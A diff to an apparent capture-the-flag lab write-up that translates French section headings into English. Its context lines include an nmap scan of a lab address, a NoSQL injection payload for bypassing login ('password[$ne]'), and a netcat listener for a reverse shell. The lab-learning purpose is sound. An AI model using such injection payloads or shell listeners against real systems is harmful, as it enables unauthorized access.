@@ -88,13 +88,13 @@ nmap -sCV -p22,5000 10.10.11.139 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2885).png" alt=""><figcaption></figcaption></figure>
 
-## Vulnerability NoSQL Injection (Bypass d'authentification)
+## NoSQL Injection Vulnerability (Authentication Bypass)
 
 Intercepting the request with Burp Suite.
 
 <figure><img src="../../../.gitbook/assets/image (2886).png" alt=""><figcaption></figcaption></figure>
 
-Test des injections classiques :
+Test classic injection payloads:
 
 ```bash
 username=admin&password[$ne]=toto
@@ -242,7 +242,7 @@ Listening:
 nc -nlvp 443
 ```
 
-#### Envoi de la charge utile :
+#### Sending the Payload :
 
 {% code overflow="wrap" %}
 ```javascript
